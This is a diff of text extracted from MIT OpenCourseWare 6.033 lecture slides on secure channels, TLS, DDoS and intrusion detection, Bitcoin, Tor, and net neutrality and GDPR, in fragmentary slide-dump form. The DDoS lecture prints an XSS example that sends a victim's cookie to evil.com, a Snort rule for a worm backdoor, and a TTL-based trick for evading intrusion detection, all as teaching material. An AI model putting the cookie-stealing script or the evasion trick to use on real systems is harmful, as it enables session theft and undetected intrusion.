@@ -1,0 +1,515 @@
+confidentiality: adversary cannot learn message contents
+integrity: adversary cannot tamper with message contents
+(if they do, client and/or server will detect it)
+encrypt(key, message) → ciphertext
+decrypt(key, ciphertext) → message
+encrypt(34fbcbd1, “hello, world”) = 0x47348f63a67926cd393d4b93c58f78c
+decrypt(34fbcbd1, “0x47348f63a67926cd393d4b93c58f78c”) = hello, world
+property: given the ciphertext, it is (virtually) impossible to
+obtain the message without knowing the key
+ciphertext
+adversary can’t determine message, but might be able to cleverly alter
+ciphertext so that it decrypts to a different message
+ciphertext, hash(ciphertext)
+no good — if the adversary changes ciphertext, it can also (correctly)
+update the hash
+MAC(key, message) → token
+MAC(34fbcbd1, “hello, world”) = 0x59cccc95723737f777e62bc756c8da5c
+property: given the message, it is (virtually) impossible to
+obtain the token without knowing the key
+(it is also impossible to go in the reverse direction)
+alice
+bob
+c = encrypt(k,
+h = MAC(k, m)
+m)
+m = decrypt(k, c)
+MAC(k, m) == h ?
+c | h
+c = encrypt(k, m | seq)
+h = MAC(k, m | seq)
+m | seq = decrypt(k, c)
+MAC(k, m | seq) == h ?
+eve
+problem: reflection attacks
+(adversary could intercept a message, re-send it at a later time in the opposite direction)
+ca = encrypt(ka, ma | seqa)
+ha = MAC(ka, ma | seqa)
+ca | ha
+ma | seqa = decrypt(ka, ca)
+MAC(ka, ma | seqa) == ha ?
+cb = encrypt(kb, mb | seqb)
+hb = MAC(kb, mb | seqb)
+cb | hb
+mb | seqb = decrypt(kb, cb)
+MAC(kb, mb | seqb) == hb ?
+problem: how do the parties know the keys?
+known: p (prime), g
+property: given gr mod p, it is (virtually) impossible to
+determine r even if you know g and p
+pick random a
+pick random b
+ga mod p
+gb mod p
+calculate
+(gb mod p)a mod p
+(ga mod p)b mod p
+key = gab mod p
+(gx mod p)y mod p = (gy mod p)x mod p = gxy mod p
+pick random e
+ge mod p
+k2 = (ge)b mod p
+k1 = (ge)a mod p
+eve can calculate
+k1 and k2
+encrypt(k1, m)
+decrypt m
+encrypt(k2, m)
+problem: alice and bob don’t know they’re not
+communicating directly
+cryptographic signatures
+allow users to verify identities using public-key cryptography
+users generate key pairs
+the two keys in the pair are related mathematically
+{public_key, secret_key}
+sign(secret_key, message) → sig
+verify(public_key, message, sig) → yes/no
+property: it is (virtually) impossible to compute sig without
+secret_key
+TLS handshake
+client
+ClientHello {version, seqc, session_id, cipher suites, compression func}
+ServerHello {version, seqs, session_id, cipher suite, compression func}
+{server certificate, CA certificates}
+client verifies authenticity of server
+ClientKeyExchange {encrypt(server_pub_key, pre_master_secret)}
+compute
+master_secret = PRF(pre_master_secret, “master secret”, seqc | seqs)
+key_block = PRF(master_secret, “key expansion”, seqc | seqs)
+= {client_MAC_key,
+server_MAC_key,
+client_encrypt_key,
+server_encrypt_key,
+Finished {sign(client_MAC_key, encrypt(client_encrypt_key,
+MAC(master_secret, previous_messages)))}
+Finished {sign(server_MAC_key, encrypt(server_encrypt_key,
+• Secure channels protect us from adversaries that can
+observer and tamper with packets in the network.
+• Encrypting with symmetric keys provides secrecy, and
+using MACs provides integrity. Diffie-Hellman key
+exchange lets us exchange the symmetric key securely.
+• To verify identities, we use public-key cryptography and
+cryptographic signatures. We often distribute public
+keys with certificate authorities, though this method is
+not perfect.
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 23
+6.033 Spring 2018
+Lecture #23
+• Combating network adversaries
+• DDoS attacks
+• Intrusion Detection
+Last time
+request
+principal
+(identifies client on
+server)
+server
+resource
+guard
+attacker’s goal
+observe or tamper with packets
+This time
+prevent legitimate access to an Internet resource
+method: DDoS attacks
+congest the service enough to make it unavailable
+botnets: large collections of compromised
+machines controlled by an attacker.
+make DDoS attacks much easier to mount
+<script> document.location = 'http://evil.com/blah.cgi?cookie=' + document.cookie; </script>
+XSS: if this script is executed on a victim’s
+machine, the attacker will get the victim’s cookie
+C&C server
+example command:
+dos <IP>
+…
+compromised machines
+(~100,000 of them)
+source: http://en.wikipedia.org/wiki/File:Botnet.svg
+© Tom-b from Wikipedia. All rights reserved. This content is excluded from our Creative Commons
+license. For more information, see https://ocw.mit.edu/help/faq-fair-use.
+network intrusion detection systems (NIDS):
+attempt to detect network attacks so that users
+can then prevent them (detection is the first
+step to prevention)
+alert tcp $EXTERNAL_NET any -> $HOME_NET 7597
+(msg:"MALWARE-BACKDOOR QAZ Worm Client Login access";
+flow:to_server,established; content:"qazwsx.hsq";
+metadata:ruleset community; reference:mcafee,98775;
+classtype:misc-activity; sid:108; rev:11;)
+for each packet:
+search packet for “root”
+problem: string might be split across packets
+stream = []
+add packet data to stream
+search stream for “root”
+problem: packets might arrive out of order
+get sequence number
+add to stream in the correct order
+problem: this is more difficult that it looks on the slide,
+and requires keeping a lot of state
+problem 2: it doesn’t even work
+attacker
+receiver
+5 hops
+15 hops
+NIDS
+seq=1: [ r ]
+seq=1: [ r ] or [ n ]
+[ r ] TTL=23 seq=1
+[ n ] TTL=17 seq=1
+X
+received by NIDS,
+not by receiver,
+because of TTL
+seq=2: [ o ] or [ i ]
+seq=2: [ o ]
+[ o ] TTL=21 seq=2
+[ i ] TTL=15 seq=2
+seq=3: [ o ]
+[ o ] TTL=20 seq=3
+seq=4: [ c ] or [ t ]
+seq=4: [ t ]
+[ c ] TTL=19 seq=4
+[ t ] TTL=27 seq=4
+additional challenge:
+some DDoS attacks mimic legitimate traffic
+GET largeFile.zip
+!
+victim’s
+webserver
+DO bigQuery
+SYN
+SYN-ACK
+ACK
+TCP handshake
+store state
+connected!
+Normal ACKs
+seq=1
+seq=2
+seq=3
+seq=4
+seq=5
+seq=6
+seq=7
+ack=1
+ack=2
+ack=3
+“Optimistic” ACKs
+victim will quickly saturate its own
+links, in some sense DoSing itself
+DNS request: src=1.2.3.4
+DNS nameservers
+(preferably DNSSEC-
+enabled)
+DNS response: dst=1.2.3.4
+DDoS traffic doesn’t even
+come from attacker-
+owned machines!
+victim’s IP:
+1.2.3.4
+attackers can also mount attacks by
+controlling routers
+© ox edia,
+nc. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+• DDoS attacks prevent legitimate access to Internet
+services. Secure channels won’t help us here. Botnets
+make DDoS attacks very practical to mount.
+• DDoS attacks are difficult to prevent because they are
+difficult to detect. Signature-matching and anomaly-
+detection help, but have their own challenges, and are
+sometimes evadable. Moreover, DDoS traffic can mimic
+legitimate traffic.
+• Network attacks are particularly devastating when parts of
+the network infrastructure are attacked (e.g., DDoSing
+the DNS root zone, making fake BGP announcements).
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 24
+6.033 Spring 2018
+Lecture #24
+• Anonymity and Digital Currency
+server
+Previous Lectures
+resource
+guard
+principal
+(identifies client on
+server)
+request
+Bitcoin and Tor
+two technologies that deal, either directly or
+somewhat-tangentially, with anonymity
+digital currency
+currency
+decentralized currency
+can we avoid having a centralized bank?
+problem: easily forgeable
+I, Karen,
+give Mark
+one coin
+Karen
+Mark
+problem: replay attacks
+!
+use digital signatures
+Karen signs the message with her secret key
+coin 18723
+use sequence numbers
+(serial numbers)
+problem: how does Mark know that Karen
+owns coin 18723?
+coin 18723!
+broadcast transactions
+everyone in the network keeps a log of all transactions
+(a “decentralized, public log”)
+For ordering, each transaction will contain a hash of the transaction that came before it
+Pete
+log
+problem: what if Katrina tries to spend with Mark and
+Pete at the same time?
+(before either party has a chance to publish the transaction)
+Katrina
+I, Katrina,
+give Pete
+coin 47289!
+idea: get consensus from “enough” of the network — let’s
+say 51% — before verifying the transaction
+problem: Sybil Attacks
+can be solved by using strong identities, but we want to be anonymous
+I, Karen, want
+to give Pete
+coin 09825
+Mark uses his log to verify that Karen owns coin 09825, and
+then sets about solving a proof-of-work to validate this
+transaction
+Once he solves it, Mark broadcasts the transaction along with
+the solution to the rest of the network
+in reality, everyone in the network is competing to
+validate the transaction first
+Karen -> Mark, 09825
+Howie -> Muriel, 78123
+Pete -> Sam, 140924
+block of (pending) transactions
+typically, users will verify a block of transactions at once, rather
+than one transaction at a time
+since each block of transactions includes a hash that points to
+the previous block, we refer to the log as the blockchain
+blockchain
+If multiple users “win” the competition at (roughly) the same
+time, the blockchain will fork
+idea: Katrina tries to validate a block that
+includes both of those transactions
+won’t work — other users will examine the block and spot inconsistencies
+idea: Katrina tries to get both transactions
+validated on the network
+won’t work — eventually network will confirm only one
+Katrina’
+give Katrina’
+coin 47289
+idea: Katrina tries to spend a coin with Pete and herself
+(Katrina’ is a Sybil of Katrina)
+Katrina would need a lot of compute power to pull this off
+•
+Bitcoin is a decentralized digital currency.  Being
+decentralized means that there is no bank; in Bitcoin,
+everyone is the bank.
+Bitcoin provides a distributed public log called the
+blockchain that can be used for purposes other than
+digital currency.  It uses proofs-of-work to prevent Sybil
+Attacks, since strong identities won’t work.
+In theory, users of Bitcoin are anonymous; in practice,
+it’s not clear how true that is.
+Mark (and rest
+of network)
+updates logs
+Mark rejects this transaction
+because of info in log
+double-spending: suppose Katrina tries to spend coin
+47289 with two different people
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 25
+6.033 Spring 2018
+Lecture #25
+• Anonymity
+• Tor
+Bitcoin and Tor
+two technologies that deal, either directly or
+somewhat-tangentially, with anonymity
+encryption with public keys
+Alice’s key pair
+Bob’s key pair
+{PKA, SKA}
+{PKB, SKB}
+Alice encrypts messages to Bob with his public key;
+Bob decrypts the messages with his secret key
+encrypt(PKB, m) = c
+decrypt(SKB, c) = m
+{PKS, SKS}
+Alice
+S
+from:A
+to:S
+XXXXXX
+problem: header links Alice to S
+Tor’s goal
+provide anonymity — only Alice should know
+that she is communicating with the server S
+- no entity in the network can receive a
+packet from Alice and send it directly to S
+- no entity in the network should keep state
+that links Alice to S
+- data should not appear the same across
+multiple packets
+things to avoid
+- no packet should say “from: Alice, to: S”
+A -> S
+P
+to:P
+XXXXX
+from:P
+problem: P knows that Alice is communicating with S
+- no entity in the network should receive a
+5: P1
+5: A,P2
+5: P1,P3
+5: P2,S
+P1
+P2
+P3
+to:P1
+(the circuit ID would also
+be included and
+encrypted, perhaps with
+some shared public key)
+from:P1
+to:P2
+from:P2
+to:P3
+from:P3
+problem: an adversary with multiple vantage points
+can observe the same data traveling from Alice to S
+XXX
+(the circuit ID would
+also be included and
+encrypted)
+1. Alice adds layers of encryption to her packet
+= encrypted with P3’s public key, etc.
+2. P1 strips off one layer of encryption and edits the header
+3. P2 strips off one layer of encryption and edits the header
+4. P3 strips off one layer of encryption and edits the header
+5. P3 sends the packet to S
+-
+!
+no packet should say “from: Alice, to: S”
+send i
+no entity in the network should receive a packet from Alice and
+t d
+ly to S
+irect
+no entity in the network should keep state that links Alice to S
+data should not appear the same across multiple packets
+https://www.torproject.org/docs/faq.html.en
+•
+Tor provides anonymity for users, preventing attackers
+from linking a sender to its receiver.
+There are still ways to attack Tor, namely by correlating
+traffic from various points in the network.
+Both Tor and Bitcoin (last lecture) deal, at least
+somewhat, with anonymity. But more importantly, they
+solve interesting technical problems and use
+cryptography (and other techniques) in clever ways.
+Understanding how they work and why they’re used will
+give you a better sense of how secure you are online.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 26
+6.033 Spring 2018
+Lecture #26
+Policy vs. Mechanism
+Previous Lectures
+net neutrality
+2015 FCC ruling prohibits three things:
+ISPs can’t block access to legal content, applications,
+1. blocking
+services, or non-harmful devices
+ISPs can’t impair or degrade traffic on the basis of
+2. throttling
+content, applications, services, or non-harmful devices
+ISPs cannot favorite some lawful traffic over other
+3. paid prioritization
+lawful traffic in exchange for “consideration of any
+kind”
+ISPs can regulate the flow of traffic to and
+from directly connected networks
+(Comcast can charge you more money for a faster connection to their network)
+the GDPR is a measure to protect users from data breaches.
+it’s based around many principles, including
+organizations must request consent in clear and plain
+1. consent
+language, and it must be easy to withdraw consent
+organizations must allow subjects to access their data,
+2. access
+transfer it to other services, and erase it
+organizations should only keep the data that is
+3. minimization
+absolutely necessary
+these regulations apply to companies that are processing
+the data of EU subjects, regardless of whether the
+company is based in the EU
+overall, the regulations advocate for privacy by design
+© Oath Tech Network. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+source: https://techcrunch.com/2018/04/17/facebook-gdpr-changes/
+where to go from here
+6.828 - Operating Systems
+6.829 - Computer Networks
+6.830/6.814 - Database Systems
+more systems
+6.858 - Computer Systems Security
+6.857 - Network and Computer Security
+6.875 - Cryptography and Cryptanalysis
+more math
+6.892/MAS.S62 - Cryptocurriencies
+the most natural
+6.824 - Distributed Systems
+follow-up to 6.033
+6.826 - Principles of Computer Systems
+6.852 - Distributed Algorithms
+6.903 - Intellectual Property
+6.904 - Ethics for Engineers
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
